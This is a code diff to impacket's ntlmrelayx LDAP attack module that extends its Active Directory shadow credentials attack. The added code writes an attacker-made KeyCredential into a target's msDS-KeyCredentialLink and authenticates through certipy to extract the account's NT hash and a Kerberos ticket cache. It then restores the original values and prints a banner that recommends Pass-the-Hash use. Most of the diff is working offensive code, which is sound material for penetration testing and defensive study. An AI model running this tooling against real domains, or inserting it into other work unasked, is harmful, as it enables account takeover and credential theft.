@@ -32,6 +32,7 @@ from ldap3.protocol.microsoft import security_descriptor_control
 from ldap3.protocol.formatters.formatters import format_sid
 from ldap3.utils.conv import escape_filter_chars
 import os
+import sys
 from Cryptodome.Hash import MD4
 from ipaddress import IPv4Address, AddressValueError
 from functools import partial
@@ -45,6 +46,142 @@ from impacket.ldap.ldaptypes import ACCESS_ALLOWED_OBJECT_ACE, ACCESS_MASK, ACCE
 from impacket.uuid import string_to_bin, bin_to_string
 from impacket.structure import Structure, hexdump
 from impacket.examples.ntlmrelayx.utils import shadow_credentials
+
+# Dynamically find and import certipy
+def find_certipy_path():
+    """
+    Attempts to locate certipy-ad installation path using multiple methods.
+    Returns the site-packages path if found, None otherwise.
+    """
+    import subprocess
+    import glob
+
+    # Method 1: Try importing directly (if installed in current environment)
+    try:
+        import certipy
+        return None  # No path needed, already importable
+    except ImportError:
+        pass
+
+    # Method 2: Use subprocess to find pipx venv location
+    try:
+        result = subprocess.run(
+            ['pipx', 'list', '--json'],
+            capture_output=True,
+            text=True,
+            timeout=5
+        )
+        if result.returncode == 0:
+            import json
+            pipx_data = json.loads(result.stdout)
+            if 'venvs' in pipx_data and 'certipy-ad' in pipx_data['venvs']:
+                venv_path = pipx_data['venvs']['certipy-ad']['metadata']['venv_dir']
+                # Find site-packages in this venv (support different Python versions)
+                site_packages = glob.glob(os.path.join(venv_path, 'lib', 'python*', 'site-packages'))
+                if site_packages:
+                    return site_packages[0]
+    except (subprocess.TimeoutExpired, FileNotFoundError, json.JSONDecodeError, KeyError):
+        pass
+
+    # Method 3: Search common pipx venv locations
+    home = os.path.expanduser('~')
+    pipx_venvs_paths = [
+        os.path.join(home, '.local', 'share', 'pipx', 'venvs', 'certipy-ad'),
+        os.path.join(home, '.local', 'pipx', 'venvs', 'certipy-ad'),
+        '/root/.local/share/pipx/venvs/certipy-ad',
+    ]
+
+    for venv_path in pipx_venvs_paths:
+        if os.path.exists(venv_path):
+            site_packages = glob.glob(os.path.join(venv_path, 'lib', 'python*', 'site-packages'))
+            if site_packages:
+                return site_packages[0]
+
+    return None
+
+def find_pywhisker_path():
+    """
+    Attempts to locate pywhisker installation path using multiple methods.
+    Returns the site-packages path if found, None otherwise.
+    """
+    import subprocess
+    import glob
+
+    # Method 1: Try importing directly (if installed in current environment)
+    try:
+        import dsinternals
+        return None  # No path needed, already importable
+    except ImportError:
+        pass
+
+    # Method 2: Use subprocess to find pipx venv location
+    try:
+        result = subprocess.run(
+            ['pipx', 'list', '--json'],
+            capture_output=True,
+            text=True,
+            timeout=5
+        )
+        if result.returncode == 0:
+            import json
+            pipx_data = json.loads(result.stdout)
+            if 'venvs' in pipx_data and 'pywhisker' in pipx_data['venvs']:
+                venv_path = pipx_data['venvs']['pywhisker']['metadata']['venv_dir']
+                # Find site-packages in this venv (support different Python versions)
+                site_packages = glob.glob(os.path.join(venv_path, 'lib', 'python*', 'site-packages'))
+                if site_packages:
+                    return site_packages[0]
+    except (subprocess.TimeoutExpired, FileNotFoundError, json.JSONDecodeError, KeyError):
+        pass
+
+    # Method 3: Search common pipx venv locations
+    home = os.path.expanduser('~')
+    pipx_venvs_paths = [
+        os.path.join(home, '.local', 'share', 'pipx', 'venvs', 'pywhisker'),
+        os.path.join(home, '.local', 'pipx', 'venvs', 'pywhisker'),
+    ]
+
+    for venv_path in pipx_venvs_paths:
+        if os.path.exists(venv_path):
+            site_packages = glob.glob(os.path.join(venv_path, 'lib', 'python*', 'site-packages'))
+            if site_packages:
+                return site_packages[0]
+
+    return None
+
+# Try to import certipy
+CERTIPY_AVAILABLE = False
+try:
+    # Suppress certipy's verbose logging before import
+    import logging
+    certipy_logger = logging.getLogger('certipy')
+    certipy_logger.setLevel(logging.ERROR)
+    certipy_logger.propagate = False
+
+    # Try to find certipy path
+    certipy_path = find_certipy_path()
+    if certipy_path:
+        sys.path.insert(0, certipy_path)
+
+    from certipy.commands.auth import Authenticate
+    from certipy.lib.target import Target as CertipyTarget, DnsResolver
+    CERTIPY_AVAILABLE = True
+except ImportError:
+    LOG.warning("Certipy not available. Shadow Credentials attack will not perform automatic authentication.")
+
+# Try to import dsinternals (from pywhisker)
+DSINTERNALS_AVAILABLE = False
+try:
+    # Try to find pywhisker path
+    pywhisker_path = find_pywhisker_path()
+    if pywhisker_path:
+        sys.path.insert(0, pywhisker_path)
+
+    from dsinternals.common.data.DNWithBinary import DNWithBinary
+    from dsinternals.common.data.hello.KeyCredential import KeyCredential as DSKeyCredential
+    DSINTERNALS_AVAILABLE = True
+except ImportError:
+    LOG.warning("dsinternals not available. Shadow Credentials backup will not include parsed JSON format.")
 
 # This is new from ldap3 v2.5
 try:
@@ -259,6 +396,7 @@ class LDAPAttack(ProtocolAttack):
 
 
     def shadowCredentialsAttack(self, domainDumper):
+        global delegatePerformed
         currentShadowCredentialsTarget = self.config.ShadowCredentialsTarget
         # If the target is not specify, we try to modify the user himself
         if not currentShadowCredentialsTarget:
@@ -268,7 +406,10 @@ class LDAPAttack(ProtocolAttack):
             LOG.info('Shadow credentials attack already performed for %s, skipping' % currentShadowCredentialsTarget)
             return
 
-        LOG.info("Searching for the target account")
+        # Mark as in-progress immediately to prevent concurrent runs
+        delegatePerformed.append(currentShadowCredentialsTarget)
+
+        LOG.info("Performing shadow credentials attack on %s" % currentShadowCredentialsTarget)
 
         # Get the domain we are in
         domaindn = domainDumper.root
@@ -281,15 +422,12 @@ class LDAPAttack(ProtocolAttack):
             return
         else:
             target_dn = result[0]
-            LOG.info("Target user found: %s" % target_dn)
 
-        LOG.info("Generating certificate")
+        LOG.info("Generating certificate and KeyCredential")
         key,certificate = shadow_credentials.createSelfSignedX509Certificate(subject=currentShadowCredentialsTarget)
-        LOG.info("Certificate generated")
-        LOG.info("Generating KeyCredential")
         keyCredential = shadow_credentials.KeyCredential(key,deviceId=shadow_credentials.getDeviceId(),currentTime=shadow_credentials.getTicksNow())
-        #LOG.info("KeyCredential generated with DeviceID: %s" % keyCredential.DeviceId.toFormatD())
-        #LOG.debug("KeyCredential: %s" % keyCredential.toDNWithBinary().toString())
+
+        # Query current attributes
         self.client.search(target_dn, '(objectClass=*)', search_scope=ldap3.BASE, attributes=['SAMAccountName', 'objectSid', 'msDS-KeyCredentialLink'])
         results = None
         for entry in self.client.response:
@@ -299,25 +437,85 @@ class LDAPAttack(ProtocolAttack):
         if not results:
             LOG.error('Could not query target user properties')
             return
+
+        # Backup existing msDS-KeyCredentialLink values
+        original_values = []
         try:
-            new_values = results['raw_attributes']['msDS-KeyCredentialLink'] + [shadow_credentials.toDNWithBinary2String( keyCredential.dumpBinary(), target_dn )]
-            LOG.info("Updating the msDS-KeyCredentialLink attribute of %s" % currentShadowCredentialsTarget)
+            if 'msDS-KeyCredentialLink' in results['raw_attributes']:
+                original_values = results['raw_attributes']['msDS-KeyCredentialLink']
+                LOG.info("Backed up %d existing msDS-KeyCredentialLink value(s)" % len(original_values))
+
+                # Parse and save backup in JSON format using dsinternals (same as pywhisker)
+                if DSINTERNALS_AVAILABLE:
+                    try:
+                        keyCredentialsJSON = {"keyCredentials": []}
+                        for dn_binary_value in original_values:
+                            try:
+                                parsed_kc = DSKeyCredential.fromDNWithBinary(DNWithBinary.fromRawDNWithBinary(dn_binary_value))
+                                keyCredentialsJSON["keyCredentials"].append(parsed_kc.toDict())
+                            except Exception as e:
+                                LOG.warning("Failed to parse keyCredential: %s, saving raw value" % str(e))
+                                keyCredentialsJSON["keyCredentials"].append(dn_binary_value.decode() if isinstance(dn_binary_value, bytes) else str(dn_binary_value))
+
+                        # Save backup to file
+                        backup_filename = "%s_keycredentials_backup_%s.json" % (
+                            currentShadowCredentialsTarget.rstrip('$'),
+                            datetime.datetime.now().strftime("%Y%m%d_%H%M%S")
+                        )
+                        with codecs.open(backup_filename, 'w', 'utf-8') as backup_file:
+                            json.dump(keyCredentialsJSON, backup_file, indent=4)
+                        LOG.info("Saved detailed backup to: %s" % backup_filename)
+                    except Exception as backup_err:
+                        LOG.warning("Failed to create JSON backup: %s" % str(backup_err))
+                else:
+                    LOG.debug("dsinternals not available, skipping detailed JSON backup")
+
+                # Check if there are multiple credentials
+                # Computer accounts have limited self-service permissions (can only handle 0-1 credential)
+                # Privileged user accounts can modify any account with multiple credentials
+                if len(original_values) > 1:
+                    is_attacking_computer = self.username.endswith('$')
+                    is_target_computer = currentShadowCredentialsTarget.endswith('$')
+
+                    # Only enforce limitation when computer account attacks computer account
+                    if is_attacking_computer and is_target_computer:
+                        LOG.error("Target computer account has %d existing shadow credentials. Attack aborted." % len(original_values))
+                        LOG.error("Computer accounts can only add/remove shadow credentials when 0-1 exist (permission limitation).")
+                        LOG.error("Clearing multiple credentials would fail. Target a computer with 0-1 credentials instead.")
+                        return
+                    else:
+                        if is_target_computer:
+                            LOG.info("Target computer account has %d existing shadow credentials. Proceeding (privileged user has admin rights)." % len(original_values))
+                        else:
+                            LOG.info("Target user account has %d existing shadow credentials. Proceeding (assuming admin privileges)." % len(original_values))
+            else:
+                LOG.info("No existing msDS-KeyCredentialLink values to backup")
+        except (KeyError, IndexError):
+            LOG.info("No existing msDS-KeyCredentialLink values to backup")
+
+        try:
+            # toDNWithBinary2String returns a string, wrap it in a list for LDAP
+            new_value_string = shadow_credentials.toDNWithBinary2String(keyCredential.dumpBinary(),target_dn)
+            new_values = [new_value_string]
+            LOG.info("Adding shadow credential to %s" % currentShadowCredentialsTarget)
+            self.client.modify(target_dn, {'msDS-KeyCredentialLink': [ldap3.MODIFY_REPLACE, []]})
+            if self.client.result['result'] != 0:
+                LOG.error("Failed to clear attribute. Result: %s" % self.client.result)
             self.client.modify(target_dn, {'msDS-KeyCredentialLink': [ldap3.MODIFY_REPLACE, new_values]})
+            LOG.debug("Modify result: %s" % self.client.result)
+
             if self.client.result['result'] == 0:
-                LOG.info("Updated the msDS-KeyCredentialLink attribute of the target object")
+                LOG.info("Shadow credential added successfully")
+
+                # Determine output path
                 if self.config.ShadowCredentialsOutfilePath is None:
                     path = ''.join(random.choice(string.ascii_letters + string.digits) for i in range(8))
                     LOG.debug("No outfile path was provided. The certificate(s) will be store with the filename: %s" % path)
                 else:
                     path = self.config.ShadowCredentialsOutfilePath
-                if self.config.ShadowCredentialsExportType == "PEM":
-                    shadow_credentials.exportPEM(certificate,key,path_to_files=path)
-                    LOG.info("Saved PEM certificate at path: %s" % path + "_cert.pem")
-                    LOG.info("Saved PEM private key at path: %s" % path + "_priv.pem")
-                    LOG.info("A TGT can now be obtained with https://github.com/dirkjanm/PKINITtools")
-                    LOG.info("Run the following command to obtain a TGT")
-                    LOG.info("python3 PKINITtools/gettgtpkinit.py -cert-pem %s_cert.pem -key-pem %s_priv.pem %s/%s %s.ccache" % (path, path, domain, currentShadowCredentialsTarget, path))
-                elif self.config.ShadowCredentialsExportType == "PFX":
+
+                # Export certificate
+                if self.config.ShadowCredentialsExportType == "PFX":
                     if self.config.ShadowCredentialsPFXPassword is None:
                         password = ''.join(random.choice(string.ascii_letters + string.digits) for i in range(20))
                         LOG.debug("No pass was provided. The certificate will be store with the password: %s" % password)
@@ -326,10 +524,133 @@ class LDAPAttack(ProtocolAttack):
                     shadow_credentials.exportPFX(certificate,key,password=password, path_to_file=path)
                     LOG.info("Saved PFX (#PKCS12) certificate & key at path: %s" % path + ".pfx")
                     LOG.info("Must be used with password: %s" % password)
+
+                    # Perform automatic authentication with certipy
+                    auth_success = False
+                    if CERTIPY_AVAILABLE:
+                        try:
+                            LOG.info("Authenticating with certificate to obtain NT hash...")
+
+                            # Get DC IP from client connection
+                            dc_ip = self.client.server.host
+
+                            # Delete existing ccache file if it exists to avoid interactive prompt
+                            ccache_filename = f"{currentShadowCredentialsTarget.rstrip('$')}.ccache"
+                            if os.path.exists(ccache_filename):
+                                try:
+                                    os.remove(ccache_filename)
+                                    LOG.debug("Removed existing ccache file: %s" % ccache_filename)
+                                except Exception as e:
+                                    LOG.warning("Failed to remove existing ccache file: %s" % str(e))
+
+                            # Create DNS resolver for certipy
+                            resolver = DnsResolver()
+
+                            # Create certipy target
+                            certipy_target = CertipyTarget(
+                                resolver=resolver,
+                                domain=domain,
+                                username=currentShadowCredentialsTarget,
+                                dc_ip=dc_ip,
+                                target_ip=dc_ip
+                            )
+
+                            # Authenticate using the PFX file path (not raw cert/key objects)
+                            # Certipy will properly load the RSA private key from the PFX file
+                            auth = Authenticate(
+                                target=certipy_target,
+                                pfx=path + ".pfx",
+                                password=password,
+                                username=currentShadowCredentialsTarget,
+                                domain=domain,
+                                no_save=False,  # Save ccache file
+                                no_hash=False
+                            )
+
+                            # Call kerberos_authentication directly to bypass cert identity validation
+                            nt_hash = auth.kerberos_authentication(
+                                username=currentShadowCredentialsTarget,
+                                domain=domain,
+                                is_key_credential=True,
+                                id_type=None,
+                                identity=None,
+                                object_sid=None,
+                                upn=f"{currentShadowCredentialsTarget}@{domain}"
+                            )
+
+                            if nt_hash and isinstance(nt_hash, str):
+                                LOG.info("NT hash: %s" % nt_hash)
+                                if auth.ccache_name:
+                                    LOG.info("Credential cache: %s" % auth.ccache_name)
+                                auth_success = True
+                            else:
+                                LOG.warning("NT hash extraction may have failed")
+
+                        except Exception as e:
+                            LOG.error("Authentication failed: %s" % str(e))
+                    else:
+                        LOG.info("Certipy not available for automatic authentication")
+
+                    # Restore original values - must clear first, then restore
+                    LOG.info("Restoring original credentials...")
+                    self.client.modify(target_dn, {'msDS-KeyCredentialLink': [ldap3.MODIFY_REPLACE, []]})
+
+                    if self.client.result['result'] == 0:
+                        # Now restore original values if they existed
+                        if original_values:
+                            self.client.modify(target_dn, {'msDS-KeyCredentialLink': [ldap3.MODIFY_REPLACE, original_values]})
+                            if self.client.result['result'] == 0:
+                                LOG.info("Original credentials restored successfully")
+                            else:
+                                LOG.error("Failed to restore original values: %s" % self.client.result['message'])
+                        else:
+                            LOG.info("Cleanup complete (no original credentials to restore)")
+                    else:
+                        LOG.error("Failed to clear shadow credential: %s" % self.client.result['message'])
+
+                    # Display credentials in attention-grabbing banner
+                    if auth_success and nt_hash:
+                        LOG.info("=" * 80)
+                        LOG.info("=" * 80)
+                        LOG.info("ATTENTION: SHADOW CREDENTIALS ATTACK SUCCESSFUL")
+                        LOG.info("=" * 80)
+                        LOG.info("Target: %s" % currentShadowCredentialsTarget)
+                        LOG.info("NT Hash: %s" % nt_hash)
+                        if auth.ccache_name:
+                            LOG.info("Ccache File: %s" % auth.ccache_name)
+                        LOG.info("")
+                        LOG.info("Use these credentials to authenticate as the compromised account:")
+                        LOG.info("  - NT hash can be used with Pass-the-Hash attacks")
+                        LOG.info("  - Ccache file can be used with: export KRB5CCNAME=%s" % auth.ccache_name if auth.ccache_name else "")
+                        LOG.info("=" * 80)
+                        LOG.info("=" * 80)
+
+                    delegatePerformed.append(currentShadowCredentialsTarget)
+
+                elif self.config.ShadowCredentialsExportType == "PEM":
+                    shadow_credentials.exportPEM(certificate,key,path_to_files=path)
+                    LOG.info("Saved PEM certificate at path: %s" % path + "_cert.pem")
+                    LOG.info("Saved PEM private key at path: %s" % path + "_priv.pem")
                     LOG.info("A TGT can now be obtained with https://github.com/dirkjanm/PKINITtools")
                     LOG.info("Run the following command to obtain a TGT")
-                    LOG.info("python3 PKINITtools/gettgtpkinit.py -cert-pfx %s.pfx -pfx-pass %s %s/%s %s.ccache" % (path, password, domain, currentShadowCredentialsTarget, path))
-                    delegatePerformed.append(currentShadowCredentialsTarget)
+                    LOG.info("python3 PKINITtools/gettgtpkinit.py -cert-pem %s_cert.pem -key-pem %s_priv.pem %s/%s %s.ccache" % (path, path, domain, currentShadowCredentialsTarget, path))
+
+                    # Restore original values for PEM export too - must clear first, then restore
+                    LOG.info("Restoring original credentials...")
+                    self.client.modify(target_dn, {'msDS-KeyCredentialLink': [ldap3.MODIFY_REPLACE, []]})
+
+                    if self.client.result['result'] == 0:
+                        # Now restore original values if they existed
+                        if original_values:
+                            self.client.modify(target_dn, {'msDS-KeyCredentialLink': [ldap3.MODIFY_REPLACE, original_values]})
+                            if self.client.result['result'] == 0:
+                                LOG.info("Original credentials restored successfully")
+                            else:
+                                LOG.error("Failed to restore original values: %s" % self.client.result['message'])
+                        else:
+                            LOG.info("Cleanup complete (no original credentials to restore)")
+                    else:
+                        LOG.error("Failed to clear shadow credential: %s" % self.client.result['message'])
             else:
                 if self.client.result['result'] == 50:
                     LOG.error('Could not modify object, the server reports insufficient rights: %s' % self.client.result['message'])
@@ -339,6 +660,15 @@ class LDAPAttack(ProtocolAttack):
                     LOG.error('The server returned an error: %s' % self.client.result['message'])
         except IndexError:
             LOG.info('Attribute msDS-KeyCredentialLink does not exist')
+        except Exception as e:
+            LOG.error('Shadow credentials attack failed: %s' % str(e))
+            # Attempt to restore on error
+            if original_values:
+                LOG.info("Attempting to restore original values after error...")
+                try:
+                    self.client.modify(target_dn, {'msDS-KeyCredentialLink': [ldap3.MODIFY_REPLACE, original_values]})
+                except:
+                    pass
         return
 
     def delegateAttack(self, usersam, targetsam, domainDumper, sid):
